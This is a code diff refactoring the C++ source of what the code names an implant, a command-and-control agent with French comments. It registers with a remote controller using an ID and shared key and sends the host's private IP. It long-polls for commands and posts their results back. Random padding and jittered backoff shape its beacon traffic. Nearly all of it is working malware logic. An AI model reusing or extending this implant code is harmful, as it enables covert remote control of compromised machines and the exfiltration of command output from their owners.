@@ -1,4 +1,5 @@
 #include "beacon.h"
+#include "c2_helpers.h"
 #include "commands.h"
 #include "config.h"
 #include "json.h"
@@ -37,54 +38,6 @@ std::string random_padding() {
 	return pad;
 }
 
-bool stop_requested() {
-	HANDLE event = stop_event();
-	return event != nullptr && WaitForSingleObject(event, 0) == WAIT_OBJECT_0;
-}
-
-// Attend `delay` ms, mais retourne des que l'arret est demande.
-// Retourne true si on doit continuer, false si arret demande.
-bool interruptible_sleep(int delay) {
-	HANDLE event = stop_event();
-	if (!event) {
-		std::this_thread::sleep_for(std::chrono::milliseconds(delay));
-		return true;
-	}
-	return WaitForSingleObject(event, static_cast<DWORD>(delay)) == WAIT_TIMEOUT;
-}
-
-// Attente exponentielle plafonnee avec jitter, apres un echec.
-int backoff_delay_ms(int step) {
-	std::uniform_int_distribution<int> percent(100 - BackoffJitterPct,
-		100 + BackoffJitterPct);
-	const int clamped = step < BackoffSteps ? step : BackoffSteps - 1;
-	return BackoffMs[clamped] * percent(rng()) / 100;
-}
-
-bool wait_backoff(const HttpReply& reply, int& failures) {
-	const int delay = backoff_delay_ms(failures);
-	++failures;
-
-	const std::string detail = (reply.result == SendResult::NetworkError)
-		? "reseau " + std::to_string(reply.error)
-		: "HTTP " + std::to_string(reply.status);
-
-	log_line("echec " + detail + ", retry dans " + std::to_string(delay / 1000) +
-		" s [tentative " + std::to_string(failures) + "]");
-	return interruptible_sleep(delay);
-}
-
-// --- Corps des requetes ----------------------------------------------------
-// JsonObject echappe chaque valeur
-
-std::string build_register_body() {
-	JsonObject body;
-	body.add("client_id", AGENT_ID)
-		.add("shared_key", AGENT_SHARED_KEY)
-		.add("ip_private", local_ipv4());
-	return body.dump();
-}
-
 std::string build_beacon_body() {
 	JsonObject body;
 	body.add("client_id", AGENT_ID).add("pad", random_padding());
@@ -103,7 +56,6 @@ std::string build_result_body(const std::string& command_id,
 }  // namespace
 
 void start_implant(Session& session) {
-    std::string session_token;
 	std::string pending_result;   // corps de /result a envoyer au tour suivant
 	int failures = 0;
 	int fast_empty_replies = 0;
@@ -120,38 +72,29 @@ void start_implant(Session& session) {
 		}
 
 		// --- 1. enregistrement aupres du controleur ------------------------
-		if (session_token.empty()) {
-			const HttpReply reply = post_json(RegisterPath, build_register_body());
-
-			if (reply.result != SendResult::Ok) {
-				if (!wait_backoff(reply, failures)) return;
+		if (session.session_token.empty()) {
+			if (!register_session(session.session_token)) {
+				// register_session a logge la cause ; on applique le backoff.
+				HttpReply dummy;
+				dummy.result = SendResult::NetworkError;
+				dummy.error = 0;
+				if (!wait_backoff(dummy, failures)) return;
 				continue;
 			}
-
-			const auto token = json_get_string(reply.body, "session_token");
-			if (reply.status != 200 || !token || token->empty()) {
-				log_line("enregistrement refuse (HTTP " + std::to_string(reply.status) +
-					") : verifier AGENT_ID et AGENT_SHARED_KEY");
-				if (!wait_backoff(reply, failures)) return;
-				continue;
-			}
-
-			session_token = *token;
 			failures = 0;
-			log_line("enregistre aupres du controleur");
 			continue;   // on enchaine sur le premier beacon
 		}
 
 		// --- 2. resultat de la commande precedente -------------------------
 		if (!pending_result.empty()) {
-			const HttpReply reply = post_json(ResultPath, pending_result, session_token);
+			const HttpReply reply = post_json(ResultPath, pending_result, session.session_token);
 
 			if (reply.result != SendResult::Ok) {
 				if (!wait_backoff(reply, failures)) return;
 				continue;
 			}
 			if (reply.status == 401) {
-				session_token.clear();      // session expiree : on se re-enregistre
+				session.session_token.clear();      // session expiree : on se re-enregistre
 				continue;
 			}
 			if (reply.status != 200) {
@@ -163,7 +106,7 @@ void start_implant(Session& session) {
 
 		// --- 3. beacon : le controleur tient la requete --------------------
 		const auto started = std::chrono::steady_clock::now();
-		const HttpReply reply = post_json(BeaconPath, build_beacon_body(), session_token);
+		const HttpReply reply = post_json(BeaconPath, build_beacon_body(), session.session_token);
 		const auto elapsed_ms = std::chrono::duration_cast<std::chrono::milliseconds>(
 			std::chrono::steady_clock::now() - started).count();
 
@@ -172,7 +115,7 @@ void start_implant(Session& session) {
 			continue;
 		}
 		if (reply.status == 401) {
-			session_token.clear();
+			session.session_token.clear();
 			continue;
 		}
 		if (reply.status != 200) {
@@ -210,8 +153,6 @@ void start_implant(Session& session) {
 		}
 
 		// --- 4. garde anti-boucle -----------------------------------------
-		// Un controleur qui ne tient pas la requete repond vide en quelques
-		// millisecondes. Sans cette temporisation, on reposterait en boucle.
 		if (elapsed_ms < FastReplyThresholdMs) {
 			if (++fast_empty_replies >= FastReplyMaxCount && !degraded) {
 				degraded = true;
